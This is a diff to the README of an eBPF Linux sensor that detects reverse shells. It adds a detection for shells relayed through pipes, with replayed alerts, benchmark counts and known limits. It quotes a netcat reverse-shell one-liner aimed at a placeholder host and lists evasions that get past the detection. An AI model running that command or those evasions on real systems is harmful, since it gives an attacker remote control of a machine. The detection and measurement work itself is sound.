@@ -6,7 +6,7 @@ A runtime security sensor for Linux built on eBPF. Small programs in the kernel 
 
 The goal is to detect reverse shells and privilege escalation by checking invariants of kernel state at the points an attacker cannot avoid (exec, fork, a change of credentials), instead of matching sequences of system calls that have a dozen equivalent spellings.
 
-> **Status: early (v0.3).** The pipeline works end to end: the life of every process, from its creation to its exit, is captured in the kernel, delivered in order, recorded and replayed, every execution is placed in its lineage and its container, and the kernel side is tested on six kernel series. The first detection, a program whose standard descriptors are a network socket, raises alerts, takes exceptions and is measured against [an attack corpus and a benign suite](#what-it-was-tried-against), with [what gets past it](docs/evasion.md) written down; the rest are being built, see [where it is going](#where-it-is-going). Nothing here should be relied on to protect a machine yet.
+> **Status: early (v0.3).** The pipeline works end to end: the life of every process, from its creation to its exit, is captured in the kernel, delivered in order, recorded and replayed, every execution is placed in its lineage and its container, and the kernel side is tested on six kernel series. Two detections raise alerts: a program whose standard descriptors are a network socket, and a shell that another process relays to the network. Both take exceptions and are measured against [an attack corpus and a benign suite](#what-it-was-tried-against), with [what gets past them](docs/evasion.md) written down; the rest are being built, see [where it is going](#where-it-is-going). Nothing here should be relied on to protect a machine yet.
 
 ## Try it
 
@@ -23,7 +23,16 @@ $ bin/shellwatch replay test/replays/direct-shell.jsonl
 
 An alert is one line. `incident` numbers the intrusion it belongs to and `change` says whether this line opens it or makes it worse. Each of those shells went on to run commands, and every one of them inherited the connection: they are counted in the incident, not printed as alerts of their own. `severity` follows what the connection can be used for: input and output on the network is `high`, and a program named like a shell is one step above. `why` says what was seen, in words. The second alert is raised when the Python process creates a child, before any shell is executed: what is checked is what the descriptors are, not which calls put them there or what the program is called. [ADR 0007](docs/adr/0007-direct-shell-is-a-state-of-the-standard-descriptors.md), [ADR 0008](docs/adr/0008-one-alert-per-incident.md)
 
-Some programs are in that state by design: a service that inetd or systemd starts on the accepted connection has it as its standard input. An exception tells the sensor so. It names the program by the identity of its executable, device and inode, and by where it runs, never by its name, and it must give a reason. [docs/exceptions.md](docs/exceptions.md)
+A second recording was made while a shell read a named pipe and `nc` carried what it read and what it wrote, the one-liner `cat f | sh -i 2>&1 | nc host port > f`. That shell has no socket at all:
+
+```console
+$ bin/shellwatch replay test/replays/relayed-shell.jsonl
+13:02:16.816820 alert incident=1 change=opened severity=high rule=R2 name=relayed-shell pid=81 ppid=77 uid=0 euid=0 comm="sh" file="/usr/bin/sh" args=["sh" "-i"] stdio=[pipe pipe pipe] peer=127.0.0.1:4444 relays=[pid=82 comm="nc" exe="/usr/bin/nc" for=input,output input_via=80 holds=tcp:127.0.0.1:32962->127.0.0.1:4444] lineage=["init" "session.sh" "relay.sh" "sh"] why=["standard input is a pipe and standard output is a pipe" "one process holds the other end of both, and a TCP socket connected to 127.0.0.1 port 4444" "the program is named like a shell or a script interpreter and was started to read what it runs from standard input: sh"]
+```
+
+Its three descriptors are pipes. `relays` names the process both of them lead to: `nc`, which holds the connection, reads what the shell prints and feeds it through the `cat` that is pid 80. The sensor learned that by asking the kernel who held the two pipes. The first time it asked, when the shell started, `nc` had not connected yet; it asked again 300 ms later, and that is the time of the alert. The answers of the kernel are events of the recording, `-show holdings` prints them, and so a replay reaches the same alert with no kernel to ask. [ADR 0010](docs/adr/0010-the-other-end-of-a-file-is-asked-for.md), [ADR 0011](docs/adr/0011-a-relayed-shell-is-a-shell-whose-two-sides-lead-to-a-connection.md)
+
+Some programs are in one of those states by design: a service that inetd or systemd starts on the accepted connection has it as its standard input, and the shell of a login over ssh is driven by sshd from a connection. An exception tells the sensor so. It names the program by the identity of its executable, device and inode, and by where it runs, never by its name, and it must give a reason. [docs/exceptions.md](docs/exceptions.md)
 
 ```console
 $ sudo bin/shellwatch run -exceptions /etc/shellwatch/exceptions.yaml
@@ -60,7 +69,8 @@ $ sudo bin/shellwatch run -show fork,exec,exit
 | `exec` | A process replaces its image | Who it is and who created it, its real and effective uid, the file that runs (device and inode, owner and mode), the path given to `execve`, the arguments, its control group, its mount and pid namespaces, and what its descriptors 0, 1 and 2 are: the kind of file and its identity and, for a socket, its family, protocol, state and both ends |
 | `fork` | A process is created. Threads are not processes and are not reported | The same facts about the new process, except the path and the arguments |
 | `exit` | The last thread of a process ends | Its exit status, or the signal that killed it |
-| `snapshot` | Once for every process that was already running when the sensor started | The same facts as `fork`, plus the path of its image |
+| `snapshot` | Once for every process that was already running when the sensor started | The same facts as `fork`, plus the path of its image and its arguments |
+| `holdings` | The sensor asked the kernel who holds a file, or what a process holds, and this is the answer | The open files that were asked about: the process, the descriptor number, what the file is, and the identity of its other end when it is a local socket or the master of a pseudo-terminal |
 | `cgroup`, `cgroup_gone` | A control group is created or removed, and once for every group that already existed | Its id and its path, which is what ties a process to its container |
 | `loss` | The kernel had to drop records because the ring buffer was full | How many, by kind of event |
 
@@ -99,6 +109,7 @@ It exits with status 1 and names the failed check when the sensor cannot run, so
 - **Identities that cannot be reused or renamed.** A process is its pid plus its start time: the kernel reuses pids, and the pair is unique while the machine is up. A file is its device plus its inode: what runs is identified by what the kernel opened, not by a path that can point somewhere else a moment later.
 - **A process table built from the events alone.** Lineage and container come from a table that never looks at the machine: it is fed the same events that get recorded, so a recording replays to the same answers. It holds a bounded number of processes, remembers one that exited only while something that is still held descends from it, and expects holes: when a pid comes back with another start time, the exit that was missed is inferred.
 - **Detections that read state, not names.** The first one asks what descriptors 0, 1 and 2 are. An internet socket that is not listening is a signal under any program name; the name only makes it more urgent. [ADR 0007](docs/adr/0007-direct-shell-is-a-state-of-the-standard-descriptors.md)
+- **The other end is asked for, not followed.** The second detection needs to know who holds the other end of a pipe or a terminal. No hook follows `pipe`, `dup` or `socketpair`: when there is a question, a BPF iterator walks the tables of open files once, and the answer travels as an event, so it is recorded and a replay asks nothing. [ADR 0010](docs/adr/0010-the-other-end-of-a-file-is-asked-for.md), [ADR 0011](docs/adr/0011-a-relayed-shell-is-a-shell-whose-two-sides-lead-to-a-connection.md)
 - **Exceptions by identity.** What is legitimate is named by the device and inode of its executable, which must belong to root, together with what it descends from or the control group it runs in. A name, a path, a link or a mount over the path neither makes nor defeats an exception. The file is read strictly and its hash is printed at startup. [ADR 0009](docs/adr/0009-exceptions-by-file-identity.md)
 - **One alert per incident.** What a suspect process starts belongs to the same incident. An alert is raised when an incident opens and again only when it gets worse, with no clock involved, so a recording replays to the same alerts. [ADR 0008](docs/adr/0008-one-alert-per-incident.md)
 - **One ordered ring.** Events travel through a BPF ring buffer shared by all CPUs, which keeps a single global order, and losses are counted per kind of event.
@@ -123,26 +134,27 @@ They are the upstream stable kernels published by [cilium/ci-kernels](https://gi
 
 ## What it was tried against
 
-The detection is run against an [attack corpus](docs/corpus.md): 50 ways of getting a shell over the network, one per script, taken from revshells.com, GTFOBins and the known ways around a sensor like this one. The lab plays the other end of each shell and asks it a question, so a technique that does not really work fails the run instead of counting as detected.
+The detections are run against an [attack corpus](docs/corpus.md): 54 ways of getting a shell over the network, one per script, taken from revshells.com, GTFOBins and the known ways around a sensor like this one. The lab plays the other end of each shell and asks it a question, so a technique that does not really work fails the run instead of counting as detected.
 
 | | Techniques | What the sensor says |
 | --- | --- | --- |
-| A shell or an interpreter with the connection on its descriptors: bash, zsh, python, perl, ruby, node, php, socat, busybox, compiled C; reverse and bind; TCP, UDP, IPv6 and MPTCP | 32 | alert |
-| The same, made hard to see: renamed, run from memory, run through `ld.so`, executed again as `/proc/self/exe`, a forged name, 32-bit system calls, a descriptor passed from another process, a listening socket connected later | 8 | alert |
-| A relayed shell: pipes, a pseudo-terminal or a local socket, with another process carrying the bytes | 7 | **nothing**, until the second detection |
+| A shell or an interpreter with the connection on its descriptors: bash, zsh, python, perl, ruby, node, php, socat, busybox, compiled C; reverse and bind; TCP, UDP, IPv6 and MPTCP | 32 | alert, by the first detection |
+| The same, made hard to see: renamed, run from memory, run through `ld.so`, executed again as `/proc/self/exe`, a forged name, 32-bit system calls, a descriptor passed from another process, a listening socket connected later | 8 | alert, by the first detection |
+| A relayed shell: pipes, a pseudo-terminal or a local socket, with another process carrying the bytes: `mkfifo` with `nc` or `telnet`, `ncat -e`, `socat`, node, a pseudo-terminal from Python; TCP and UDP | 8 | alert, by the second detection |
+| A relayed shell written to get past the second detection: a copy of the shell under another name, a shell given a loop with `-c`, two relays in a row | 3 | **nothing**, each a known limit |
 | An implant that uses no shell | 2 | **nothing**, out of scope |
 | A shell that is only ever given built-in commands | 1 | **nothing** until its first program |
 
-Every one of the 50 gives the expected verdict on each kernel of the matrix; `make lab` runs them, and so does [a workflow](.github/workflows/lab.yml), in virtual machines, on the runner and with the attacks inside a container. What gets past the sensor, and why, is in [docs/evasion.md](docs/evasion.md).
+Every one of the 54 gives the expected verdict on each kernel of the matrix; `make lab` runs them, and so does [a workflow](.github/workflows/lab.yml), in virtual machines, on the runner and with the attacks inside a container. What gets past the sensor, and why, is in [docs/evasion.md](docs/evasion.md).
 
-The other side is measured too. A [benign suite](docs/benign.md) of 17 scenarios of ordinary work runs next to the sensor: ssh with and without a terminal, scp, rsync, git and ansible over ssh, `curl | sh`, a clone and a build as a CI job does them, `make -j`, `npm install`, tmux, services made with socat and rsync, and building and entering containers with Docker. Nothing is raised about any of them once two programs have an exception: the two that sshd hands every connection to, which is exactly the shape the detection looks for, and a service started the way inetd starts one.
+The other side is measured too. A [benign suite](docs/benign.md) of 19 scenarios of ordinary work runs next to the sensor: a login over ssh, commands over ssh with and without a terminal, scp, rsync, git and ansible over ssh, `curl | sh`, a clone and a build as a CI job does them, `make -j`, `npm install`, tmux, services made with socat and rsync, and building and entering containers with Docker. Nothing is raised about any of them once sshd and a service started the way inetd starts one have their exceptions: sshd hands every connection to a program as its standard input and drives the shell of a login from that connection, which are exactly the two shapes the detections look for.
 
 ## Where it is going
 
 | Detection | What is checked | State |
 | --- | --- | --- |
 | Direct shell | At every exec and fork, and for what was already running: is standard input, output or error a network socket, whatever the binary is called | **detects** (R1) |
-| Relayed shell | An interpreter reading commands from a pipe, FIFO, socket pair or pty whose other end is held by a process with a network connection | planned |
+| Relayed shell | For a shell or an interpreter started to read commands from a pipe, FIFO, socket pair or pty: who holds the other end of what it reads and of what it writes, and does that process hold a network connection | **detects** (R2) |
 | Root without a legitimate path | A transition to uid 0 that is neither the exec of a setuid binary nor a change the old credentials allowed | planned |
 | Credential integrity | Credentials that changed without going through the kernel's own commit path | planned |
 | Foreign code in a setuid process | A setuid-root process mapping or executing a file that does not belong to root | planned |
@@ -151,12 +163,14 @@ Alongside the detections: the [evasion matrix](docs/evasion.md), which grows wit
 
 ## Limitations today
 
-- One detection so far. A service that is handed a connection as its standard descriptors by design, as inetd does, raises an alert until an [exception](docs/exceptions.md) is written for it. sshd is such a service, and needs two; [the example file](examples/exceptions.yaml) has them.
+- Two detections so far. A service that is handed a connection as its standard descriptors by design, as inetd does, raises an alert until an [exception](docs/exceptions.md) is written for it, and so does a program that drives a shell from a connection by design. sshd is both, and needs three; [the example file](examples/exceptions.yaml) has them.
 - An exception takes the identity of a program when the sensor starts. After an upgrade replaces the program the sensor has to be restarted, and a program inside a container cannot be named yet.
-- A shell that reaches the network through a pipe, a terminal or a local socket held by another process has no network socket of its own and is not detected yet. That is the next detection. Seven techniques of the corpus measure it.
+- A relayed shell is looked for among the programs named like a shell or an interpreter that were started to read commands from standard input. A copy of the shell under another name, a shell given a loop with `-c`, and two relays in a row joined by a local socket get past it; three techniques of the corpus measure that. [docs/evasion.md](docs/evasion.md#the-relayed-shell)
+- A relayed shell is found when the kernel answers who holds its other end, not at the instant it starts: a few milliseconds later when the relay is already connected, up to a minute and a half later when the relay connects long after and the shell creates no process. One that is gone by then is not found.
+- Asking the kernel is a walk of every open file of the machine: 28 ms on one with 100,000 files open, as measured in a virtual machine. The sensor asks at most five times a second, and about thirteen times a minute when no shell is starting.
 - Alerts are printed as text. A machine-readable output for them is not there yet.
 - The path of an execution is the one given to `execve`, so it can be relative; the file that actually runs is identified by device and inode. Arguments are cut at 512 bytes and paths at 255, and the cut is marked.
-- The arguments of processes that were already running when the sensor started are not known.
+- The arguments of processes that were already running when the sensor started are read from `/proc`, where the process itself can rewrite them, and only their first 512 bytes.
 - Descriptors 0, 1 and 2 are read when a process is created, when it executes and when the sensor starts. One that changes in between is not seen until the next of those moments, so a program that puts a socket on its own descriptors and never creates a process is not detected until it runs its first program. [docs/evasion.md](docs/evasion.md)
 - The two ends of a socket are reported for IPv4 and IPv6 only. Any other socket is reported by its family.
 - Container context comes from the unified control group hierarchy (cgroup v2). On a machine that only uses the old hierarchies a process is not tied to its container.
